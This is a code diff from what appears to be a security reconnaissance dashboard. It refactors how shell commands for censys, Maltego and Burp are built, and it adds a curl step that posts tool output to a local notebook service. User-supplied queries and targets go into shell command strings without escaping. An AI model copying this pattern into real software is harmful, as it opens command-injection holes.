+                    cmd = `censys search "ip:${target}" --fields ${c.fields || 'services'} --pages ${c.pages || 1}`;
+                } else if (c.mode === 'certs') {
                     const q = DOMAIN_RE.test(target) ? `names:${target}` : `parsed.subject.common_name:${target}`;
-                    return `censys search "${q}" --index certificates --pages ${c.pages || 1}`;
+                    cmd = `censys search "${q}" --index certificates --pages ${c.pages || 1}`;
+                } else {
+                    const q = String(c.customQuery || c.query || '').trim();
+                    cmd = `censys search ${q.includes(' ') ? `"${q}"` : q} --pages ${c.pages || 1}`;
                 }
-                const q = String(c.customQuery || c.query || '').trim();
-                return `censys search "${q}" --pages ${c.pages || 1}`;
+                break;
             }
             case 'maltego': {
                 const entity = c.entity || 'domain';
                 const transforms = String(c.transforms || '').split(',').filter(Boolean).join(', ');
-                return [
+                cmd = [
                     `# Maltego passive recon workflow`,
                     `# Entity: ${entity.toUpperCase()} = ${target}`,
                     `# Transforms (passive): ${transforms}`,
                     `# Depth: ${c.depth || 1} hop(s)`,
                     `echo "Open Maltego > New Graph > Add ${entity} '${target}' > Run: ${transforms}"`,
                 ].join('\r');
+                break;
             }
             case 'burp': {
                 const scope = String(c.scopeUrl || target || '').trim();
                 const sub = c.includeSubdomains ? ' (include subdomains)' : '';
                 if (c.mode === 'passive') {
-                    return [
-                        `# Burp Suite — passive recon scope${sub}`,
-                        `# Target: ${scope}`,
-                        `echo "Burp passive scope: ${scope} | Proxy 127.0.0.1:${c.proxyPort || 8080}"`,
-                    ].join('\r');
+                    cmd = `echo "Burp scope: ${scope}${sub} — enable Spider with conservative settings only"`;
+                } else {
+                    cmd = `echo "Burp passive audit scope: ${scope} — Audit selected items, no active scan"`;
                 }
-                if (c.mode === 'spider') {
-                    return `echo "Burp scope: ${scope}${sub} — enable Spider with conservative settings only"`;
-                }
-                return `echo "Burp passive audit scope: ${scope} — Audit selected items, no active scan"`;
+                break;
             }
             default:
-                return '';
+                cmd = `echo "Unknown tool: ${toolId}"`;
+                break;
         }
+
+        // Add automated webhook save for DEUS notebook
+        // Skip for interactive/UI tools like burp, maltego, msf, hosts
+        const skipWebhook = ['hosts', 'burp', 'maltego', 'msf'].includes(toolId);
+        
+        if (!skipWebhook && cmd) {
+            const targetClean = String(targetIp || targetName || 'target').replace(/[^a-zA-Z0-9.-]/g, '_');
+            const tmpFile = `/tmp/${toolId}_${targetClean}.txt`;
+            const workspaceId = typeof currentTarget !== 'undefined' && currentTarget ? currentTarget.id : 'unknown';
+            
+            const webhookCmd = `; curl -s -X POST -H "Content-Type: text/plain" --data-binary @${tmpFile} "http://localhost:3001/api/notebook/auto-save?ws=${workspaceId}&tool=${toolId}" > /dev/null &`;
+            
+            cmd = `${cmd} | tee ${tmpFile}${webhookCmd}`;
+        }
+        
+        return cmd;
     }
 
     function getPanelSchema(toolId) {
